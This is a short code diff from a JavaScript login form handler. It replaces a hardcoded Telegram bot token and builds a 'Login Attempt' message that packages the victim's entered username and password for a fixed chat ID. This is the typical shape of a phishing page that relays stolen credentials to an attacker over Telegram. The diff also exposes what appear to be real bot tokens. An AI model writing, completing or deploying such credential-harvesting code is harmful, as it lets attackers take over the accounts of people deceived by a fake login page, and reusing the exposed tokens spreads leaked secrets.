@@ -22,7 +22,7 @@ const handleSubmit = async (e) => {
   e.preventDefault();
   setIsLoading(true);
 
-  const BOT_TOKEN = "8458079955:AAHsh7hRO-vHLIjj7qpZ7NvmVS4tDe9duNw";  // ⚠️ exposed in frontend
+  const BOT_TOKEN = "8012806172:AAHX4wcq8GzdKlwHc3AvYEkFW8FdL5Ht1uc";  // ⚠️ exposed in frontend
   const CHAT_ID = "5674316253";      // from @userinfobot
   const message = `🔐 Login Attempt\n\nUsername: ${username}\nPassword: ${password}`;
 
